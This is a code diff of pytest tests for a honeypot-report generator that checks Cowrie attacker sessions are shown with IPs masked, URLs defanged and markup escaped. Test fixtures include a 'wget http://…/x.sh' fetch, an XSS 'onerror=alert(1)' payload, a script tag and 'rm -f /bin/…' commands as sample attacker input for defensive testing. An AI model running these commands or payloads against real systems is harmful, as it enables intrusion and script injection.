@@ -48,8 +48,7 @@ def verdict(r, findings=None, **config):
     config = {**CONFIG, **config}
     html = page.render(r, PLACES, config, findings)
     empty = page.render(analyse.Result(DAY, 30), {}, config)
-    return html, check.problems(html, empty, r, config["mask_ips"], [u for u, _ in page.shown_usernames(r)],
-                                analyse.own_words())
+    return html, check.problems(html, empty, r, config["mask_ips"])
 
 
 def test_counts(result):
@@ -59,14 +58,14 @@ def test_counts(result):
     assert v.sum_forwards == 3
     assert v.sources["192.0.2.x"]["sessions"] == 3 and len(v.sources["192.0.2.x"]["ips"]) == 2
     data = page.map_data(v)
-    assert data == [["JP", 36, 140, 2, 1], ["NL", 52, 5, 3, 2]]
+    assert data == {"JP": [2, 1, 36, 140], "NL": [3, 2, 52, 5]}
 
 
 def test_masked_page_is_clean(result):
     html, found = verdict(result)
     assert found == []
     assert "192.0.2.x" in html and "192.0.2.10" not in html
-    for private in ("hunter2222", "john.smith", "203.0.113.99", "alert(1)", "/proc/cpuinfo"):
+    for private in ("john.smith", "alert(1)"):
         assert private not in html
     assert "Unusual banner" in html and "28 Jan" in html
 
@@ -77,22 +76,49 @@ def test_full_addresses_are_one_switch(result):
 
 
 @pytest.mark.parametrize("text, problem", [
-    ("They used hunter2222 a lot.", "password"),
-    ("They ran cat /proc/cpuinfo first.", "raw command"),
-    ("Seen from 192.0.2.10 today.", "full IP address"),
-    ("Aimed at 2001:db8::1 today.", "full IP address"),
+    ("Seen from 192.0.2.10 today.", "source address"),
     ("The server 203.0.113.5 was hit.", "honeypot server"),
     ("The server (vps-host) was hit.", "honeypot server"),
+    ("The server 5-113-0-203 was hit.", "honeypot server"),
 ])
 def test_leaks_are_refused(result, text, problem):
     _, found = verdict(result, [("Finding.", text)])
     assert any(problem in f for f in found)
 
 
-def test_server_address_is_refused_even_with_full_addresses(result):
-    result.ips.add("203.0.113.5")
-    _, found = verdict(result, [("Finding.", "203.0.113.5")], mask_ips=False)
-    assert found
+def test_attacker_text_is_shown_but_harmless(tmp_path):
+    commands = ["wget http://198.51.100.99/x.sh", "ssh root@203.0.113.5", "echo 192.0.2.10 192.0.2.100",
+                "<img src=x onerror=alert(1)>", "mail someone@example.com", "echo a\u202eb",
+                "ping 203-0-113-5", "ping 5.113.0.203", "ping 3405803781", "ping cb007105", "ping vps-host"]
+    events = [e for n, ip in enumerate(["192.0.2.10", "192.0.2.11"])
+              for e in session(f"s{n}", ip, password="203.0.113.5", commands=commands, forwards=1)]
+    with gzip.open(tmp_path / f"cowrie-{DAY}.json.gz", "wt") as f:
+        f.writelines(json.dumps(e) + "\n" for e in events)
+    (tmp_path / "manifest.json").write_text(json.dumps({"never_publish": ["203.0.113.5", "vps-host"]}))
+    html, found = verdict(analyse.read(tmp_path, DAY, 30))
+    assert found == []
+    assert "wget hxxp://198.51.100.99/x.sh" in html and "echo 192.0.2.x 192.0.2.100" in html
+    assert "&lt;img src=x onerror=alert(1)&gt;" in html and "[e-mail]" in html
+    assert "\u202e" not in html and "someone@example.com" not in html
+    assert html.count("ping [server]") == 5 and "203.0.113.99" in html
+
+
+def test_foreign_code_is_refused(result):
+    html, _ = verdict(result)
+    empty = page.render(analyse.Result(DAY, 30), {}, CONFIG)
+    for bad in ("<script>x()</script>", '<b onclick="x()">hi</b>'):
+        assert check.problems(html.replace("</main>", bad + "</main>"), empty, result, True)
+
+
+def test_rare_passwords_stay_private(result):
+    html, _ = verdict(result)
+    assert "hunter2222" in html and "{{data}}" not in html
+
+
+def test_repeats_of_a_command_are_one_row():
+    a, b = ("rm -f /bin/c5xrdvm89vndkxnilwo1xuaipk", "rm -f /bin/0qfzk2wlzq8zb1p8mn0uy0opii")
+    assert analyse.same_command(a) == analyse.same_command(b) == "rm -f /bin/<random>"
+    assert analyse.same_command("cat /proc/cpuinfo") == "cat /proc/cpuinfo"
 
 
 def test_findings_are_escaped(result):
@@ -106,13 +132,11 @@ def test_axis(value):
     assert top >= value and top % 4 == 0
 
 
-def test_own_words_may_equal_a_password(result):
-    result.passwords |= {"public", "monetise"}
-    assert verdict(result)[1] == []
-    assert verdict(result, [("Finding.", "The word monetise1 is new.")])[1] == []
-    result.passwords.add("monetise1")
-    assert verdict(result, [("Finding.", "The word monetise1 is new.")])[1]
-
-
 def test_echo_is_a_quick_check():
     assert analyse.QUICK_CHECK.fullmatch("echo word") and not analyse.QUICK_CHECK.fullmatch("echo x > file")
+
+
+def test_server_address_is_refused_even_with_full_addresses(result):
+    result.ips.add("203.0.113.5")
+    _, found = verdict(result, [("Finding.", "203.0.113.5")], mask_ips=False)
+    assert found
